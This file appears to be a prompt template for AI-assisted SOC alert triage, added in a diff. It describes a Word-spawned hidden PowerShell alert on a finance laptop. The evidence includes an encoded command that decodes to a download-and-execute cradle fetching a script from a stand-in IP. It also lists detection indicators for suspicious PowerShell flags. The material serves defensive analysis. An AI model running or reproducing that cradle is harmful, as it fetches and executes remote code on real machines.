@@ -1,0 +1,57 @@
+You are assisting a SOC analyst with alert triage. Base your conclusions only on the evidence provided. Clearly separate observed facts from hypotheses. Do not claim that compromise is confirmed unless the evidence proves it. Use clear, professional language.
+
+ALERT DETAILS
+
+Alert ID: SOC-2026-0001
+Title: Suspicious Encoded PowerShell Execution
+Original Severity: High
+Timestamp: 2026-08-05T10:42:16Z
+
+USER AND DEVICE
+
+Username: jdoe
+Department: Finance
+Hostname: FIN-LT-204
+Operating System: Windows 11
+Internal IP: 10.20.15.34
+
+PROCESS EVIDENCE
+
+Parent Process: WINWORD.EXE
+Process: powershell.exe
+Command Line: powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAwAC4AMgAuADEAMAA6ADgAMAA4ADAALwB1AHAAZABhAHQAZQAuAHAAcwAxACcAKQA=
+Decoded Command: IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.10:8080/update.ps1')
+
+NETWORK EVIDENCE
+
+Destination IP: 192.0.2.10
+Destination Port: 8080
+URL: http://192.0.2.10:8080/update.ps1
+
+ENRICHMENT RESULTS
+
+Risk Score: 95
+Risk Level: Critical
+Suspicious Indicators: ['-encodedcommand', '-enc', '-windowstyle hidden', '-noprofile', '-nop']
+Risk Reasons: ['Office application WINWORD.EXE spawned PowerShell.', 'Suspicious PowerShell options detected: -encodedcommand, -enc, -windowstyle hidden, -noprofile, -nop', 'Decoded command attempts to download remote content.', 'Decoded command contains a remote URL.', 'The process generated an outbound network connection.', 'Device risk is currently Medium.']
+
+Provide the response using these sections:
+
+1. Investigation Summary
+2. Observed Facts
+3. Likely Attack Hypothesis
+4. Alternative Benign Explanation
+5. MITRE ATT&CK Mapping
+6. Confidence Level
+7. Missing Evidence
+8. Recommended Investigation Actions
+9. Recommended Containment Actions
+10. Detection Improvement Idea
+
+Requirements:
+
+- Keep observed facts separate from assumptions.
+- Assign confidence as Low, Medium, or High.
+- Explain why each MITRE technique applies.
+- State when evidence is insufficient.
+- Do not invent users, devices, files, hashes, IP addresses, or events.
